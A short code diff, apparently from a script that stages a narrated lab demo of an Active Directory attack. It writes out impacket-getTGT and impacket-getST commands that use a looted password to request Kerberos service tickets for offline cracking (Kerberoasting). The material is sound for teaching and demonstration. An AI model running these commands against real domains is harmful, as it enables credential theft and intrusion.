@@ -187,7 +187,7 @@ SPNS = ["MSSQLSvc/sqlrpt01.lab.local:1433", "MSSQLSvc/sql01.lab.local:1433",
 def s04_bait():
     b = clear(KALI)
     b += red("The quiet way", "He stops touching the host and asks the domain, over the wire, for a ticket of his own.")
-    b += kali("impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2", hold=6, must="Saving ticket")
+    b += kali("cd ~/op && impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2", hold=6, must="Saving ticket")
     b += red("A ticket for every service", "One roastable ticket per service account, each crackable offline at home.")
     b += kali("export KRB5CCNAME=~/op/n.salem.ccache; for s in " + " ".join(SPNS) +
               "; do impacket-getST -k -no-pass -spn $s lab.local/n.salem -dc-ip 192.168.56.129 "
